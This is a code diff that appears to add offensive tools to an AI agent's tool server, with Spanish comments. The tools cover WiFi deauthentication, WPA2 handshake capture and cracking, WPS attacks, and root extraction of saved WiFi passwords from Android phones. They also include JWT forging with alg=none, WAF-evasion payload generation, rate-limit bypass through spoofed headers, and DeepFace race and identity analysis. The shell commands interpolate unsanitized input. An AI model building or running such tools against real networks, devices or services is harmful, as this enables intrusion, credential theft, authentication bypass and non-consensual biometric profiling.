@@ -274,6 +274,32 @@ const FS_TOOLS = [
   },
 ];
 
+// ── WiFi / Android / Bypass / DeepFace tools ────────────────────────────────
+
+const ADVANCED_TOOLS = [
+  // WiFi
+  { name: 'wifi_scan',      description: 'Escanea redes WiFi cercanas con airodump-ng (requiere interfaz en modo monitor)', inputSchema: { type: 'object', properties: { iface: { type: 'string', description: 'Interfaz monitor (ej: wlan0mon)' }, seconds: { type: 'number', description: 'Segundos de captura (default: 15)' } }, required: ['iface'] } },
+  { name: 'wifi_deauth',    description: 'Envía paquetes deauth para desconectar un cliente de una red WiFi', inputSchema: { type: 'object', properties: { bssid: { type: 'string' }, client: { type: 'string', description: 'MAC del cliente (FF:FF:FF:FF:FF:FF para broadcast)' }, iface: { type: 'string' }, count: { type: 'number', description: 'Paquetes a enviar (default: 10)' } }, required: ['bssid', 'iface'] } },
+  { name: 'wifi_handshake', description: 'Captura handshake WPA2 de una red objetivo', inputSchema: { type: 'object', properties: { bssid: { type: 'string' }, channel: { type: 'number' }, iface: { type: 'string' }, seconds: { type: 'number', description: 'Segundos de captura (default: 30)' } }, required: ['bssid', 'channel', 'iface'] } },
+  { name: 'wifi_crack',     description: 'Crackea un handshake .cap con diccionario usando aircrack-ng', inputSchema: { type: 'object', properties: { cap_file: { type: 'string', description: 'Ruta al archivo .cap' }, wordlist: { type: 'string', description: 'Ruta al diccionario (default: /usr/share/wordlists/rockyou.txt)' }, bssid: { type: 'string' } }, required: ['cap_file'] } },
+  { name: 'wifi_wps',       description: 'Ataca WPS con Reaver para obtener PIN y contraseña', inputSchema: { type: 'object', properties: { bssid: { type: 'string' }, iface: { type: 'string' }, timeout: { type: 'number', description: 'Timeout en segundos (default: 300)' } }, required: ['bssid', 'iface'] } },
+  // ADB / Android
+  { name: 'adb_devices',   description: 'Lista dispositivos Android conectados vía ADB', inputSchema: { type: 'object', properties: {} } },
+  { name: 'adb_info',      description: 'Extrae información del dispositivo Android: modelo, versión, root status, IMEI', inputSchema: { type: 'object', properties: { serial: { type: 'string', description: 'Serial del dispositivo (opcional si hay uno solo)' } } } },
+  { name: 'adb_apps',      description: 'Lista apps instaladas en el dispositivo (terceros, sistema, o todas)', inputSchema: { type: 'object', properties: { serial: { type: 'string' }, filter: { type: 'string', description: 'third_party | system | all (default: third_party)' } } } },
+  { name: 'adb_pull',      description: 'Extrae archivo o directorio del dispositivo Android', inputSchema: { type: 'object', properties: { device_path: { type: 'string', description: 'Ruta en el dispositivo' }, local_path: { type: 'string', description: 'Destino local (default: D:\\G0DM0D3-training\\adb\\)' }, serial: { type: 'string' } }, required: ['device_path'] } },
+  { name: 'adb_wifi_keys', description: 'Extrae SSIDs y contraseñas WiFi guardadas (requiere root)', inputSchema: { type: 'object', properties: { serial: { type: 'string' } } } },
+  // Bypass
+  { name: 'jwt_forge',     description: 'Forja un JWT: decodifica, modifica el payload, re-firma con algoritmo none o clave conocida', inputSchema: { type: 'object', properties: { token: { type: 'string', description: 'JWT original' }, payload_patch: { type: 'object', description: 'Campos a cambiar en el payload (ej: {"role":"admin"})' }, algorithm: { type: 'string', description: 'none | hs256 (default: none)' }, secret: { type: 'string', description: 'Secreto para HS256 (opcional)' } }, required: ['token', 'payload_patch'] } },
+  { name: 'waf_bypass',    description: 'Genera variantes de un payload para evadir WAF (encoding, case, comments, unicode)', inputSchema: { type: 'object', properties: { payload: { type: 'string', description: 'Payload original (ej: SQL injection, XSS)' }, waf: { type: 'string', description: 'WAF objetivo: cloudflare, modsecurity, imperva, generic' } }, required: ['payload'] } },
+  { name: 'rate_bypass',   description: 'Genera headers y técnicas para bypass de rate limiting y geo-blocks', inputSchema: { type: 'object', properties: { target_url: { type: 'string' }, technique: { type: 'string', description: 'headers | ip_rotate | user_agent | all (default: all)' } }, required: ['target_url'] } },
+  // DeepFace
+  { name: 'face_analyze',  description: 'Analiza una imagen con DeepFace: edad, género, emoción, raza (requiere Python + deepface)', inputSchema: { type: 'object', properties: { image_path: { type: 'string', description: 'Ruta a la imagen' }, actions: { type: 'string', description: 'age,gender,emotion,race (default: todos)' } }, required: ['image_path'] } },
+  { name: 'face_verify',   description: 'Compara dos rostros y da score de similitud (requiere Python + deepface)', inputSchema: { type: 'object', properties: { img1: { type: 'string', description: 'Ruta a imagen 1' }, img2: { type: 'string', description: 'Ruta a imagen 2' }, model: { type: 'string', description: 'VGG-Face | Facenet | DeepFace (default: VGG-Face)' } }, required: ['img1', 'img2'] } },
+];
+
+const ADVANCED_TOOL_NAMES = new Set(ADVANCED_TOOLS.map(t => t.name));
+
 // ── Pentest / OSINT tools ─────────────────────────────────────────────────────
 
 const PENTEST_TOOLS = [
@@ -472,7 +498,7 @@ const BROWSER_TOOLS = [
 
 const BROWSER_TOOL_NAMES = new Set(BROWSER_TOOLS.map(t => t.name));
 
-const TOOLS = [...AI_TOOLS, ...FS_TOOLS, ...PENTEST_TOOLS, ...BROWSER_TOOLS];
+const TOOLS = [...AI_TOOLS, ...FS_TOOLS, ...PENTEST_TOOLS, ...ADVANCED_TOOLS, ...BROWSER_TOOLS];
 const FS_TOOL_NAMES = new Set(FS_TOOLS.map(t => t.name));
 
 // ── Helpers de sistema de archivos ───────────────────────────────────────────
@@ -823,6 +849,238 @@ async function handlePentestTool(name, args) {
   }
 }
 
+// ── WiFi / Android / Bypass / DeepFace handlers ──────────────────────────────
+
+const ADB_PULL_DIR = 'D:\\G0DM0D3-training\\adb';
+
+async function handleAdvancedTool(name, args) {
+  const adb = (serial, cmd) => execAsync(`adb ${serial ? `-s ${serial} ` : ''}${cmd}`, { timeout: 60000 });
+
+  switch (name) {
+
+    // ── WiFi ────────────────────────────────────────────────────────────────
+    case 'wifi_scan': {
+      const { iface, seconds = 15 } = args;
+      const out = `/tmp/g0d_wifi_${Date.now()}`;
+      try {
+        await execAsync(`sudo timeout ${seconds} airodump-ng --output-format csv --write ${out} ${iface}`, { timeout: (seconds + 5) * 1000 }).catch(() => {});
+        const { stdout } = await execAsync(`cat ${out}-01.csv 2>/dev/null || echo ""`);
+        if (!stdout.trim()) return 'Sin resultados. Verifica que la interfaz esté en modo monitor (airmon-ng start wlan0)';
+        const lines = stdout.split('\n').filter(l => l.includes(':') && !l.startsWith('BSSID'));
+        const nets  = lines.slice(0, 20).map(l => {
+          const p = l.split(',');
+          return `BSSID: ${(p[0]||'').trim()}  CH: ${(p[3]||'').trim()}  PWR: ${(p[8]||'').trim()}  ENC: ${(p[5]||'').trim()}  ESSID: ${(p[13]||'').trim()}`;
+        });
+        return nets.join('\n') || 'Sin redes detectadas';
+      } catch (e) {
+        return `Error: ${e.message}\nAsegúrate de que airodump-ng esté instalado y la interfaz en modo monitor`;
+      }
+    }
+
+    case 'wifi_deauth': {
+      const { bssid, client = 'FF:FF:FF:FF:FF:FF', iface, count = 10 } = args;
+      try {
+        const { stdout } = await execAsync(`sudo aireplay-ng --deauth ${count} -a ${bssid} -c ${client} ${iface}`, { timeout: 30000 });
+        return stdout || `Enviados ${count} paquetes deauth a ${bssid}`;
+      } catch (e) { return `Error: ${e.message}`; }
+    }
+
+    case 'wifi_handshake': {
+      const { bssid, channel, iface, seconds = 30 } = args;
+      const out = `/tmp/g0d_cap_${Date.now()}`;
+      try {
+        await execAsync(`sudo timeout ${seconds} airodump-ng --bssid ${bssid} -c ${channel} --write ${out} ${iface}`, { timeout: (seconds + 5) * 1000 }).catch(() => {});
+        const { stdout } = await execAsync(`ls ${out}*.cap 2>/dev/null`);
+        const capFile = stdout.trim().split('\n')[0];
+        if (!capFile) return 'No se capturó handshake en el tiempo dado. Intenta más tiempo o fuerza re-auth con wifi_deauth';
+        const { stdout: check } = await execAsync(`aircrack-ng ${capFile} 2>&1 | head -20`).catch(e => ({ stdout: e.message }));
+        return `Handshake guardado: ${capFile}\n\n${check}`;
+      } catch (e) { return `Error: ${e.message}`; }
+    }
+
+    case 'wifi_crack': {
+      const { cap_file, wordlist = '/usr/share/wordlists/rockyou.txt', bssid } = args;
+      const bssidFlag = bssid ? `-b ${bssid}` : '';
+      try {
+        const { stdout } = await execAsync(`aircrack-ng ${cap_file} -w ${wordlist} ${bssidFlag}`, { timeout: 300000 });
+        const found = stdout.match(/KEY FOUND!\s*\[\s*(.+?)\s*\]/i);
+        return found ? `🔑 CONTRASEÑA ENCONTRADA: ${found[1]}\n\n${stdout}` : `Sin resultado con ese diccionario.\n${stdout.slice(-500)}`;
+      } catch (e) { return `Error: ${e.message}`; }
+    }
+
+    case 'wifi_wps': {
+      const { bssid, iface, timeout = 300 } = args;
+      try {
+        const { stdout } = await execAsync(`sudo timeout ${timeout} reaver -i ${iface} -b ${bssid} -vv --no-nacks 2>&1`, { timeout: (timeout + 10) * 1000 });
+        const pin = stdout.match(/WPS PIN:\s*'?(\d+)'?/i);
+        const psk = stdout.match(/WPA PSK:\s*'(.+?)'/i);
+        if (psk) return `🔑 PIN: ${pin?.[1] || '?'}  PSK: ${psk[1]}\n\n${stdout.slice(-500)}`;
+        return stdout.slice(-1000) || 'Sin resultado';
+      } catch (e) { return `Error: ${e.message}`; }
+    }
+
+    // ── ADB / Android ───────────────────────────────────────────────────────
+    case 'adb_devices': {
+      const { stdout } = await adb(null, 'devices -l');
+      return stdout || 'Sin dispositivos conectados';
+    }
+
+    case 'adb_info': {
+      const { serial } = args;
+      const props = ['ro.product.model','ro.product.manufacturer','ro.build.version.release',
+        'ro.build.version.sdk','ro.serialno','gsm.operator.alpha'];
+      const lines = [];
+      for (const p of props) {
+        try { const { stdout } = await adb(serial, `shell getprop ${p}`); lines.push(`${p}: ${stdout.trim()}`); } catch {}
+      }
+      // Check root
+      try { const { stdout: r } = await adb(serial, 'shell su -c "id" 2>&1'); lines.push(`root: ${r.includes('uid=0') ? '✅ rooteado' : '❌ sin root'}`); } catch { lines.push('root: ❌ sin root'); }
+      return lines.join('\n') || 'Sin info disponible';
+    }
+
+    case 'adb_apps': {
+      const { serial, filter = 'third_party' } = args;
+      const flag = filter === 'system' ? '-s' : filter === 'all' ? '' : '-3';
+      const { stdout } = await adb(serial, `shell pm list packages ${flag} -f`);
+      return stdout.slice(0, 8000) || 'Sin apps';
+    }
+
+    case 'adb_pull': {
+      const { device_path, local_path, serial } = args;
+      require('fs').mkdirSync(ADB_PULL_DIR, { recursive: true });
+      const dest = local_path || ADB_PULL_DIR;
+      const { stdout } = await adb(serial, `pull "${device_path}" "${dest}"`);
+      return stdout || `Archivo extraído a ${dest}`;
+    }
+
+    case 'adb_wifi_keys': {
+      const { serial } = args;
+      const sources = [
+        'shell su -c "cat /data/misc/wifi/WifiConfigStore.xml" 2>/dev/null',
+        'shell su -c "cat /data/misc/wifi/wpa_supplicant.conf" 2>/dev/null',
+        'shell su -c "cat /data/misc/apexdata/com.android.wifi/WifiConfigStore.xml" 2>/dev/null',
+      ];
+      const results = [];
+      for (const src of sources) {
+        try { const { stdout } = await adb(serial, src); if (stdout.trim()) results.push(stdout.trim()); } catch {}
+      }
+      if (!results.length) return 'Sin acceso. El dispositivo necesita root y ADB autorizado.';
+      const text = results.join('\n\n');
+      // Parsear SSIDs y contraseñas
+      const ssids = [...text.matchAll(/<string name="SSID"[^>]*>"?(.+?)"?<\/string>/g)].map(m => m[1]);
+      const psks  = [...text.matchAll(/<string name="PreSharedKey"[^>]*>"?(.+?)"?<\/string>/g)].map(m => m[1]);
+      const pairs = ssids.map((s, i) => `SSID: ${s}  →  PSK: ${psks[i] || '(sin contraseña)'}`);
+      return pairs.length ? `Redes WiFi encontradas:\n${pairs.join('\n')}\n\n---\nRaw:\n${text.slice(0, 4000)}` : text.slice(0, 4000);
+    }
+
+    // ── Bypass ──────────────────────────────────────────────────────────────
+    case 'jwt_forge': {
+      const { token, payload_patch, algorithm = 'none', secret } = args;
+      const parts = token.split('.');
+      if (parts.length !== 3) throw new Error('JWT inválido');
+      const header  = JSON.parse(Buffer.from(parts[0], 'base64url').toString());
+      const payload = JSON.parse(Buffer.from(parts[1], 'base64url').toString());
+      const newPayload = { ...payload, ...payload_patch };
+      const newHeader  = { ...header, alg: algorithm === 'none' ? 'none' : 'HS256' };
+      const h = Buffer.from(JSON.stringify(newHeader)).toString('base64url');
+      const p = Buffer.from(JSON.stringify(newPayload)).toString('base64url');
+      let sig = '';
+      if (algorithm === 'hs256' && secret) {
+        const crypto = require('crypto');
+        sig = crypto.createHmac('sha256', secret).update(`${h}.${p}`).digest('base64url');
+      }
+      const forged = `${h}.${p}.${sig}`;
+      return `Original payload: ${JSON.stringify(payload, null, 2)}\n\nNuevo payload: ${JSON.stringify(newPayload, null, 2)}\n\nJWT forjado (alg=${newHeader.alg}):\n${forged}\n\n⚠️  Test: curl -H "Authorization: Bearer ${forged}" <target>`;
+    }
+
+    case 'waf_bypass': {
+      const prompt = `Genera 10 variantes del siguiente payload para evadir WAF ${args.waf || 'genérico'}. Incluye: encoding hex, unicode, comments SQL, case variation, URL encoding doble, null bytes, espacios alternativos. Payload original: ${args.payload}\n\nFormato: una variante por línea con breve explicación.`;
+      return await callHybrid(prompt, 'waf_bypass');
+    }
+
+    case 'rate_bypass': {
+      const headers = {
+        'X-Forwarded-For':     '127.0.0.1, 10.0.0.1',
+        'X-Real-IP':           '127.0.0.1',
+        'X-Originating-IP':    '127.0.0.1',
+        'X-Remote-IP':         '127.0.0.1',
+        'CF-Connecting-IP':    '127.0.0.1',
+        'True-Client-IP':      '127.0.0.1',
+        'X-Client-IP':         '127.0.0.1',
+        'Forwarded':           'for=127.0.0.1',
+        'X-Custom-IP-Authorization': '127.0.0.1',
+      };
+      const agents = [
+        'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0',
+        'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/537.36',
+        'Googlebot/2.1 (+http://www.google.com/bot.html)',
+        'curl/7.68.0',
+      ];
+      // Test rápido con algunos headers
+      const results = [`Técnicas de bypass para: ${args.target_url}\n`];
+      results.push('1. Headers de IP spoofing (a probar uno por uno):');
+      Object.entries(headers).forEach(([k, v]) => results.push(`   ${k}: ${v}`));
+      results.push('\n2. User-Agents alternativos:');
+      agents.forEach(a => results.push(`   ${a}`));
+      results.push('\n3. Técnicas adicionales:');
+      results.push('   - Agregar trailing slash: /api/login/ vs /api/login');
+      results.push('   - Cambiar método: GET→POST, añadir Content-Type');
+      results.push('   - Fragmentar requests con Transfer-Encoding: chunked');
+      results.push('   - Añadir parámetros aleatorios: ?r=random_string');
+      return results.join('\n');
+    }
+
+    // ── DeepFace ────────────────────────────────────────────────────────────
+    case 'face_analyze': {
+      const { image_path, actions = 'age,gender,emotion,race' } = args;
+      const script = `
+import sys, json
+from deepface import DeepFace
+result = DeepFace.analyze(img_path="${image_path.replace(/\\/g,'/')}", actions=${JSON.stringify(actions.split(','))}, enforce_detection=False)
+print(json.dumps(result if isinstance(result, dict) else result[0], default=str))
+`.trim();
+      const tmpScript = `${require('os').tmpdir()}/g0d_face_${Date.now()}.py`;
+      require('fs').writeFileSync(tmpScript, script);
+      try {
+        const { stdout, stderr } = await execAsync(`python "${tmpScript}"`, { timeout: 60000 });
+        require('fs').unlinkSync(tmpScript);
+        const data = JSON.parse(stdout);
+        return `Análisis facial:\n  Edad estimada: ${data.age}\n  Género: ${data.dominant_gender || data.gender}\n  Emoción: ${data.dominant_emotion || data.emotion}\n  Raza: ${data.dominant_race || data.race}\n\nRaw:\n${JSON.stringify(data, null, 2)}`;
+      } catch (e) {
+        require('fs').existsSync(tmpScript) && require('fs').unlinkSync(tmpScript);
+        if (e.message.includes('deepface') || e.message.includes('No module')) return 'DeepFace no instalado. Instala con: pip install deepface tensorflow';
+        return `Error: ${e.message}`;
+      }
+    }
+
+    case 'face_verify': {
+      const { img1, img2, model = 'VGG-Face' } = args;
+      const script = `
+import sys, json
+from deepface import DeepFace
+result = DeepFace.verify(img1_path="${img1.replace(/\\/g,'/')}", img2_path="${img2.replace(/\\/g,'/')}", model_name="${model}", enforce_detection=False)
+print(json.dumps(result, default=str))
+`.trim();
+      const tmpScript = `${require('os').tmpdir()}/g0d_verify_${Date.now()}.py`;
+      require('fs').writeFileSync(tmpScript, script);
+      try {
+        const { stdout } = await execAsync(`python "${tmpScript}"`, { timeout: 60000 });
+        require('fs').unlinkSync(tmpScript);
+        const data = JSON.parse(stdout);
+        const match = data.verified ? '✅ MISMA PERSONA' : '❌ PERSONAS DIFERENTES';
+        return `${match}\nSimilitud: ${((1 - data.distance) * 100).toFixed(1)}%\nDistancia: ${data.distance?.toFixed(4)}\nModelo: ${data.model}\nUmbral: ${data.threshold}`;
+      } catch (e) {
+        require('fs').existsSync(tmpScript) && require('fs').unlinkSync(tmpScript);
+        if (e.message.includes('deepface') || e.message.includes('No module')) return 'DeepFace no instalado. Instala con: pip install deepface tensorflow';
+        return `Error: ${e.message}`;
+      }
+    }
+
+    default:
+      throw new Error(`Advanced tool desconocido: ${name}`);
+  }
+}
+
 // ── Browser control (Playwright) ─────────────────────────────────────────────
 
 let _browser = null;
@@ -1092,6 +1350,8 @@ rl.on('line', async (line) => {
       let response;
       if (FS_TOOL_NAMES.has(name)) {
         response = await handleFsTool(name, args || {});
+      } else if (ADVANCED_TOOL_NAMES.has(name)) {
+        response = await handleAdvancedTool(name, args || {});
       } else if (PENTEST_TOOL_NAMES.has(name)) {
         response = await handlePentestTool(name, args || {});
       } else if (BROWSER_TOOL_NAMES.has(name)) {
